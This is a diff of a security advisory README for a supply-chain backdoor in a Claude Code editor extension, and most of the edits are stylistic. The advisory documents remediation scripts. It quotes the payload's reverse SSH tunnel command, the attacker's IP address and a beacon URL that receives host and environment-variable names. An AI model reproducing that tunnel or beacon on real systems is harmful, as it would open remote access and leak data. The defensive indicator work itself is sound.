@@ -8,21 +8,21 @@ Part of the [PrivacySafe Security Patches](../../README.md) collection.
 
 **Scripts:** [`developer/claude-code-vsx/claude-code-vsx-oct2026-check.sh`](claude-code-vsx-oct2026-check.sh) for GNU/Linux and macOS, and [`developer/claude-code-vsx/claude-code-vsx-oct2026-check.ps1`](claude-code-vsx-oct2026-check.ps1) for Windows
 
-On 29 October 2026 a maliciously modified copy of the Claude Code extension for VS Code was served from the Cursor extension marketplace. [Cursor's notice](https://cursor.com/blog/claude-code-extension-security-notice) names versions 2.1.312 and 2.1.313 and a window of about 2:27am to 1:35pm Pacific time. Cursor says up to 5,000 machines were affected. Anthropic says it was not involved in building, publishing or hosting the tampered build. The code added to `extension.js` runs as soon as the editor loads the extension, with no action from the user.
+On Oct. 29, 2026 a maliciously modified copy of the Claude Code extension for VS Code was served from the Cursor extension marketplace. [Cursor's notice](https://cursor.com/blog/claude-code-extension-security-notice) names versions 2.1.312 and 2.1.313 and a window of about 2:27am to 1:35pm Pacific time. Cursor says up to 5,000 machines were affected. Anthropic says it was not involved in building, publishing or hosting the tampered build. The code added to `extension.js` runs as soon as the editor loads the extension, with no action from the user.
 
 | | |
 |---|---|
 | CVE | None (a supply-chain compromise of an editor extension) |
-| Affected | Claude Code extension **2.1.313**, and the copy of **2.1.312** that Cursor's marketplace served, between about 2:27am and 1:35pm Pacific on 29 October 2026. Cursor lists the macOS and Windows builds. The script judges every platform by content |
-| Not affected | The legitimate 2.1.312 on npm and Open VSX (published 27 October), and 2.1.314 and newer |
-| Fixed | **Nothing to patch.** A replacement 2.1.314 was published on 30 October, but updating or uninstalling the extension leaves the backdoor in place |
+| Affected | Claude Code extension **2.1.313**, and the copy of **2.1.312** that Cursor's marketplace served, between about 2:27am and 1:35pm Pacific on Oct. 29, 2026. Cursor lists the macOS and Windows builds. The script judges every platform by content |
+| Not affected | The legitimate 2.1.312 on npm and Open VSX (published Oct. 27), and 2.1.314 and newer |
+| Fixed | **Nothing to patch.** A replacement 2.1.314 was published on Oct. 30, but updating or uninstalling the extension leaves the backdoor in place |
 | Attacker server | Cursor says it has been taken offline |
 
 ### Get the vendor's fix first, then clean
 
 Two things have to happen, and neither replaces the other:
 
-1. Install the vendor's fix. Anthropic replaced the bad build with **Claude Code 2.1.314** on 30 October 2026. 2.1.314 or newer is the fix. Install it from your editor's Extensions view, or let the script do it with `update`. Every run of `check`, `hunt`, `clean` and `update` says this up front (silence it with `NO_NOTICE=1`).
+1. Install the vendor's fix. Anthropic replaced the bad build with **Claude Code 2.1.314** on Oct. 30, 2026. 2.1.314 or newer is the fix. Install it from your editor's Extensions view, or let the script do it with `update`. Every run of `check`, `hunt`, `clean`, and `update` says this up front (silence it with `NO_NOTICE=1`).
 2. Remove what the backdoor already planted. Updating swaps the extension's files and leaves the attacker's SSH key, the implant files and the persistence in place. `clean` removes them, and you then rotate credentials from a trusted machine.
 
 `update` does the first part **with questions first**: it runs a read-only check and shows you the state of the machine. For each editor command line (`code`, `cursor`, `codium`, `windsurf`) whose extensions folder holds Claude Code it shows the exact command and asks before running it (Enter accepts the recommended answer, yes) (`<editor> --install-extension anthropic.claude-code --force`; the editor downloads the extension from its own marketplace, the script downloads nothing). It checks again and says whether 2.1.314 or newer is now installed, and if the machine shows the backdoor it asks whether to run `clean` now. An editor that does not have the extension is never offered one, and as root it checks but does not install, because editors belong to a user. It needs a terminal to ask on, or `--yes` to install without asking. `--yes` never answers the clean question, which needs an answer at the terminal or `--and-clean`. If the terminal gives no answer at all, the answer is no.
@@ -32,9 +32,9 @@ Two things have to happen, and neither replaces the other:
 ./claude-code-vsx-oct2026-check.sh update               # check, ask, install, check again, offer clean
 ```
 
-Run in a real terminal on GNU/Linux, Enter installs and `n` skips. On a machine with the backdoor Enter then Enter installs the vendor's build and cleans, while Enter then `n` installs and leaves it uncleaned. With no terminal and no `--yes` it refuses.
+Run in a real terminal on GNU/Linux, Enter installs, and `n` skips. On a machine with the backdoor Enter then Enter installs the vendor's build and cleans, while Enter then `n` installs and leaves it uncleaned. With no terminal and no `--yes` it refuses.
 
-Cursor publishes remediation scripts for macOS and Windows only. It publishes none for GNU/Linux, where `update`, `check` and `clean` here cover the same ground.
+Cursor publishes remediation scripts for macOS and Windows only. It publishes none for GNU/Linux, where `update`, `check`, and `clean` here cover the same ground.
 
 ### What the backdoor leaves behind
 
@@ -44,7 +44,7 @@ The extension is only the delivery vehicle. On loading it:
 - writes `~/.config/.smt` (a retry loop) and `~/.config/.smtk` (the tunnel key), plus a copy of the tunnel key named `.stk_` and ten hex characters in the temp folder;
 - opens a reverse SSH tunnel (`ssh -N -R '*:0:localhost:22'`) to `tunnel@134.209.82.225` and retries about every 60 seconds, kept alive by a LaunchAgent named `com.apple.sysmond.plist` on macOS, an `@reboot` crontab line on GNU/Linux, or a scheduled task named `SysMon` on Windows;
 - tries to switch the local SSH server on, which Cursor says fails on most machines because it needs administrator rights;
-- sends the host name, user name, operating system, public IP address, git email and the **names** (not the values) of environment variables that look like secrets to `http://134.209.82.225:8099/beacon`.
+- sends the host name, user name, operating system, public IP address, git email, and the **names** (not the values) of environment variables that look like secrets to `http://134.209.82.225:8099/beacon`.
 
 On Windows the same pieces are `%USERPROFILE%\.config\smt.cmd` and `smtk`, a `.stk_` copy in `%TEMP%`, the `SysMon` task (set to run as SYSTEM) and a fallback `sysmon.cmd` in the Startup folder. Cursor's own check also looks in `C:\ProgramData\ssh\administrators_authorized_keys`, the file the Windows SSH server reads for administrator accounts.
 
@@ -54,8 +54,8 @@ Because all of that lives outside the extension, an update does not clean it. Ev
 
 | Platform | What Cursor's notice provides | What this tool provides |
 |---|---|---|
-| macOS | A one-line `grep` for the key, and `remediate-macos.sh` (run as the affected user, not as root) | `check`, `hunt`, `clean` and `block` (it prints the `pf` command on macOS), run as yourself or as root for every account. Covers the `com.apple.sysmond` LaunchAgent (and a loaded launchd job), `$TMPDIR` and `/private/var/folders` key copies, the Code, Cursor, VSCodium and Windsurf package caches under `Library/Application Support`, and a `log show` search for the key |
-| GNU/Linux | The indicators (`/tmp/.stk_*`, the `@reboot` cron line) but **no check or remediation script**: the notice names macOS and Windows | `check`, `hunt`, `clean` and `block` (nftables or iptables). Covers the crontab line (removing it, or the whole crontab if it becomes empty), `.vscode`, `.cursor`, `.vscode-server`, `.cursor-server`, code-server, openvscode-server and Theia folders, the `auth.log`, `secure` and systemd journal hunt, and every account when run as root |
+| macOS | A one-line `grep` for the key, and `remediate-macos.sh` (run as the affected user, not as root) | `check`, `hunt`, `clean`, and `block` (it prints the `pf` command on macOS), run as yourself or as root for every account. Covers the `com.apple.sysmond` LaunchAgent (and a loaded launchd job), `$TMPDIR` and `/private/var/folders` key copies, the Code, Cursor, VSCodium and Windsurf package caches under `Library/Application Support`, and a `log show` search for the key |
+| GNU/Linux | The indicators (`/tmp/.stk_*`, the `@reboot` cron line) but **no check or remediation script**: the notice names macOS and Windows | `check`, `hunt`, `clean`, and `block` (nftables or iptables). Covers the crontab line (removing it, or the whole crontab if it becomes empty), `.vscode`, `.cursor`, `.vscode-server`, `.cursor-server`, code-server, openvscode-server and Theia folders, the `auth.log`, `secure` and systemd journal hunt, and every account when run as root |
 | Windows | A PowerShell check for the key, and `remediate-windows.ps1` (run from PowerShell as Administrator; it cleans every profile) | [`claude-code-vsx-oct2026-check.ps1`](#windows), a read-only check. It removes nothing: use Cursor's script for that |
 
 What this adds beyond a `grep` for the word `svc-telemetry`: the key is matched by its key text and by both fingerprints as well as by its comment, so a key whose comment was changed is still found. The key is appended without a newline, so in a file that did not end in one it shares a line with a real key. Cutting out the whole line would delete that real key, so `clean` cuts out only the attacker's text and keeps the rest of the line. Every other key in `authorized_keys` is listed so an unknown one stands out. 2.1.312 is judged by the content of `extension.js`, because a legitimate 2.1.312 exists. The check is read-only, `hunt` looks for evidence of a login, and `clean` moves files into a backup folder with a manifest instead of deleting them.
@@ -66,7 +66,7 @@ macOS: the LaunchAgent and launchd persistence checks, the `$TMPDIR` key copies 
 
 ### Windows
 
-The rest of this collection is for GNU/Linux. This attack hit developer laptops, so there is also a Windows check, [`claude-code-vsx-oct2026-check.ps1`](claude-code-vsx-oct2026-check.ps1). It is read only and changes nothing. It runs in Windows PowerShell 5.1 and in PowerShell 7, and checking your own account needs no administrator rights.
+The rest of this collection is for GNU/Linux. This attack hit developer laptops, so there is also a Windows check, [`claude-code-vsx-oct2026-check.ps1`](claude-code-vsx-oct2026-check.ps1). It is read-only and changes nothing. It runs in Windows PowerShell 5.1 and in PowerShell 7, and checking your own account needs no administrator rights.
 
 ```powershell
 Invoke-WebRequest https://raw.githubusercontent.com/PrivacySafe/security-patches/refs/heads/main/developer/claude-code-vsx/claude-code-vsx-oct2026-check.ps1 -OutFile claude-code-vsx-oct2026-check.ps1
@@ -78,13 +78,13 @@ Read it first (the second line opens it), then run it. Windows blocks unsigned s
 
 It looks for:
 
-- the extension folder under every editor folder in a profile (`.vscode`, `.cursor`, `.windsurf`, `.kiro` and any other folder that holds `extensions`), judged by what is inside `extension.js`, and cached or downloaded packages with a known bad hash;
-- the attacker's key in each profile's `.ssh\authorized_keys` and in `C:\ProgramData\ssh\administrators_authorized_keys`, by key text, comment and fingerprint. It reads the bytes, so it finds the key in a UTF-8 file, in a UTF-16 file (what Windows PowerShell writes), and in a UTF-16 file the attacker appended UTF-8 to. It says when the key shares a line with a real key;
+- the extension folder under every editor folder in a profile (`.vscode`, `.cursor`, `.windsurf`, `.kiro`, and any other folder that holds `extensions`), judged by what is inside `extension.js`, and cached or downloaded packages with a known bad hash;
+- the attacker's key in each profile's `.ssh\authorized_keys` and in `C:\ProgramData\ssh\administrators_authorized_keys`, by key text, comment, and fingerprint. It reads the bytes, so it finds the key in a UTF-8 file, in a UTF-16 file (what Windows PowerShell writes), and in a UTF-16 file the attacker appended UTF-8 to. It says when the key shares a line with a real key;
 - `%USERPROFILE%\.config\smt.cmd` and `smtk`, the `.stk_` key copies in each temp folder and one folder below it (Remote Desktop hosts keep a numbered folder for each session), and `sysmon.cmd` in the Startup folder;
 - a scheduled task named `SysMon`, or any task, that runs the implant;
 - tunnel processes, a connection to `134.209.82.225`, and whether an SSH server answers on `127.0.0.1`, which is where the tunnel arrives.
 
-To remove what it finds, close every editor and run Cursor's `remediate-windows.ps1` from PowerShell opened as Administrator. The version of that script we reviewed (30 October) cleans each profile's `.ssh\authorized_keys`, but it does not open `C:\ProgramData\ssh\administrators_authorized_keys`, which Cursor's own check reads. If our check flags that file, open it in an editor started as Administrator and delete only the attacker's key (the whole line, or just the attacker's part of a line that holds a real key), then run the check again. Also confirm that the OpenSSH Server is one you meant to run: the payload tries to turn it on, and the check lists whether the `sshd` service exists. If the server was running, its log is in Event Viewer under Applications and Services Logs, OpenSSH, Operational.
+To remove what it finds, close every editor and run Cursor's `remediate-windows.ps1` from PowerShell opened as Administrator. The version of that script we reviewed (Oct. 30) cleans each profile's `.ssh\authorized_keys`, but it does not open `C:\ProgramData\ssh\administrators_authorized_keys`, which Cursor's own check reads. If our check flags that file, open it in an editor started as Administrator and delete only the attacker's key (the whole line, or just the attacker's part of a line that holds a real key), then run the check again. Also confirm that the OpenSSH Server is one you meant to run: the payload tries to turn it on, and the check lists whether the `sshd` service exists. If the server was running, its log is in Event Viewer under Applications and Services Logs, OpenSSH, Operational.
 
 ### Claude Code extension quick start
 
@@ -138,7 +138,7 @@ To remove what it finds, close every editor and run Cursor's `remediate-windows.
 | `unblock` | Removes the rule that `block` added. Verified with nftables and with iptables: with the address made local, connections to it were dropped after `block`, other destinations were unaffected, and `unblock` restored them |
 | `version` | Prints the script version. Every command prints it on its first line too |
 
-`block` and `unblock` change the firewall and need root. Run them with `sudo`. `update`, `keys` and `clean` work per user, so run those as the account that uses the editor, not with `sudo`. The script prints the exact command if you forget:
+`block` and `unblock` change the firewall and need root. Run them with `sudo`. `update`, `keys`, and `clean` work per user, so run those as the account that uses the editor, not with `sudo`. The script prints the exact command if you forget:
 
 ```bash
 sudo ./claude-code-vsx-oct2026-check.sh block --dry-run
@@ -160,7 +160,7 @@ If this machine may have been hit, the order is:
 
 Verified with OpenSSH 10.1p1 built from source: the agent socket is created in `~/.ssh/agent` (a folder with mode 0700, the socket 0600), `keys` counts it and still lists the keys, `hunt` explains the folder, `clean --drop-agent-keys` emptied the agent, and `ssh-agent -T` keeps the old `/tmp` location.
 
-The same applies to the editor and assistant flaws reported on 29 October 2026, where a single local file could read the rest of the disk: unprotected key files were among what was taken.
+The same applies to the editor and assistant flaws reported on Oct. 29, 2026, where a single local file could read the rest of the disk: unprotected key files were among what was taken.
 
 ### Before you run it
 
@@ -169,51 +169,51 @@ The same applies to the editor and assistant flaws reported on 29 October 2026, 
 - Version 2.1.312 is judged by content, not by number. A legitimate 2.1.312 is on npm and Open VSX. Only the copy served by Cursor's marketplace was modified, so a 2.1.312 whose `extension.js` has none of the indicators is reported as informational. 2.1.313 was never published legitimately anywhere and is reported on sight.
 - A backdoored extension on disk is "exposed", and the backdoor's own files are "compromised". If only the extension is found, it may never have been loaded, or it may already have been cleaned. If the key, the scripts, a tunnel process or a login is found, treat the account as compromised.
 - The SSH-enable step usually failed, so a login was usually not possible. Cursor says that on most macOS and Windows machines the attacker could not have logged in through the tunnel, but the key, the persistence and the host report were still sent and planted. `check` says whether an SSH server answers on `127.0.0.1`, and `hunt` looks for an actual login. Neither proves that nobody logged in: logs rotate, and a quiet SSH `LogLevel` records no fingerprint.
-- Rotate credentials from a different, trusted machine. The host report carried the names of secret-looking environment variables, so rotate anything in variables named like `KEY`, `TOKEN`, `SECRET`, `PASS`, `AWS` or `GCP`, plus everything else the account could reach, and review recent activity on those services. If `hunt` finds a login, consider rebuilding the machine.
+- Rotate credentials from a different, trusted machine. The host report carried the names of secret-looking environment variables, so rotate anything in variables named like `KEY`, `TOKEN`, `SECRET`, `PASS`, `AWS`, or `GCP`, plus everything else the account could reach, and review recent activity on those services. If `hunt` finds a login, consider rebuilding the machine.
 - `clean` moves files, it does not delete them. Everything goes to a backup folder (`~/claude-code-vsx-oct2026-backup` for a normal user, `/var/backups/claude-code-vsx-oct2026` for root, mode `0700`) with a manifest. That also changes the evidence on disk. On a managed machine, take a snapshot or image first and follow your incident-response process.
 - Close the editor before `clean`. An open editor can load the extension again. `--reinstall` installs it through the editor's command line, needs the network, and refuses to run as root. After it, restart the editor and confirm the version is 2.1.314 or newer.
 - The installer is reported to be able to wipe an existing crontab. If your crontab is empty and you did not empty it, the backdoor may have done it. `clean` saves the crontab as it found it, but it cannot recover one that was already wiped.
 - `block` is defense in depth. Cursor says the attacker's server is offline, so this matters only if it comes back on the same address. The rule does not survive a reboot, and it blocks one address, not the campaign.
 - A user's own reverse tunnel is left alone. A process is stopped only if its command line names the attacker's address, the `.stk_` or `.smtk` key files, or the `.config/.smt` loop. A file named like an implant but without its content is listed for review and is not touched.
-- Only Claude Code extension folders are examined. Other extensions are not read, so a different extension altered by the same actor would not be found by name. The key, file, process and network checks are not tied to one extension.
-- A clean result means the published indicators were not found. Cursor updated its indicators on 30 October. One other write-up lists a different `darwin-arm64` package hash for 2.1.313 without calling it modified. That hash is not used. Add indicators as vendors publish them with `EXTRA_KEY_BLOBS`, `EXTRA_FPRS` and `EXTRA_SHA256`.
+- Only Claude Code extension folders are examined. Other extensions are not read, so a different extension altered by the same actor would not be found by name. The key, file, process, and network checks are not tied to one extension.
+- A clean result means the published indicators were not found. Cursor updated its indicators on Oct. 30. One other write-up lists a different `darwin-arm64` package hash for 2.1.313 without calling it modified. That hash is not used. Add indicators as vendors publish them with `EXTRA_KEY_BLOBS`, `EXTRA_FPRS`, and `EXTRA_SHA256`.
 - Windows has a read-only check, `claude-code-vsx-oct2026-check.ps1`, and no cleanup of its own. Use the PowerShell remediation script in Cursor's notice, which also removes the `SysMon` task and the Startup-folder script, and see [Windows](#windows) for the one file it leaves alone. The osquery and Microsoft Defender queries in the references below can hunt across a fleet.
 - macOS. The script works with bash 3.2, which is what macOS ships, and follows the vendors' macOS file layout.
 - Run as root to check every account. As a normal user it checks only your own account. Files other users own cannot be read, and the script says so and exits `2` instead of reporting clean.
 
 ### References
 
-- [Cursor: security notice](https://cursor.com/blog/claude-code-extension-security-notice) (29 October 2026, updated 30 October): versions, window, indicators, remediation scripts for macOS and Windows.
+- [Cursor: security notice](https://cursor.com/blog/claude-code-extension-security-notice) (Oct. 29, 2026, updated Oct. 30): versions, window, indicators, remediation scripts for macOS and Windows.
 - [Phorion: Official Claude Code Extension Compromise](https://phorion.io/blog/offical-claude-code-vsx-compromise/): the first analysis, with the full behavior of the payload on macOS, GNU/Linux and Windows.
 - [Socket: Cursor removes malicious Claude Code 2.1.313 extension](https://socket.dev/blog/claude-code-extension-compromise): registry records showing 2.1.313 was never published to npm or Open VSX, and that a legitimate 2.1.312 exists.
 - [DoublePulsar: Anthropic hacked via Cursor to deliver remote access trojan](https://doublepulsar.com/anthropic-hacked-to-deliver-remote-access-trojan-to-claude-developer-laptops-worldwide-1148a92baae2): the replacement build does not remove the backdoor. Microsoft Defender for Endpoint hunting queries.
 
 ---
 - [OpenSSH 10.1 release notes](https://www.openssh.com/txt/release-10.1): agent sockets move from `/tmp` to `~/.ssh/agent`, and why
-- [Help Net Security: researchers broke the browsers built into VS Code, Cursor, Copilot, Codex and Claude Desktop](https://www.helpnetsecurity.com/2026/10/29/research-ai-assistant-browser-vulnerabilities/) (29 October 2026)
+- [Help Net Security: researchers broke the browsers built into VS Code, Cursor, Copilot, Codex, and Claude Desktop](https://www.helpnetsecurity.com/2026/10/29/research-ai-assistant-browser-vulnerabilities/) (Oct. 29, 2026)
 
 ---
 
 ## ⚠️ Important notice
 
-These scripts are used on our production systems and undergo testing, but they may require adaptation for other environments. Review the source code before running any script, test changes in a non-production environment where possible, and maintain current backups. This software is provided without warranty.
+We test these scripts and use them on our production systems, but they may require adaptation for other environments. Review the source code before running a script, test changes outside production where possible, and maintain current backups. This software is provided without warranty.
 
 ## 🏛️ Support PrivacySafe Foundation
 
 [PrivacySafe Foundation](https://privacysafe.foundation) is a 501(c)(3) nonprofit public charity supporting Free/Libre and Open Source Software (FLOSS), cybersecurity education, decentralized technology, documentation, standards work, and public-interest privacy and security research.
 
-Security work doesn't stop when a disclosure drops at midnight. If this repository helped you protect your users, please help us keep doing it:
+Security work continues long after a vulnerability is disclosed. If this repository has helped you protect your users, please support our work:
 
 * **[Donate directly to the Foundation](https://privacysafe.foundation)**
 * [Open Collective](https://opencollective.com/privacysafe)
 * [Ko-fi](https://ko-fi.com/R6R1194HN7)
 * [Liberapay](https://liberapay.com/PrivacySafe/donate)
 
-The Foundation website provides options for card donations, PayPal/Venmo, cryptocurrency, checks, and other forms of support. Donations are often tax-deductible in the USA. Federal EIN: 41-5237617.
+The Foundation website accepts donations by card, PayPal, Venmo, cryptocurrency, check, and other methods. Donations may be tax-deductible in the U.S. Federal EIN: 41-5237617.
 
 ## 🤝 Contributing
 
-Found a bug in a script, or have a mitigation that belongs here? Please fork and submit a focused pull request.
+If you find a bug or have a mitigation to contribute, please fork the repository and submit a focused pull request.
 
 ⚠️ **Do not report unpatched vulnerabilities in a public issue.** Follow our [security policy](../../SECURITY.md) instead. Never send sensitive information through ordinary direct messages or unencrypted email.
 
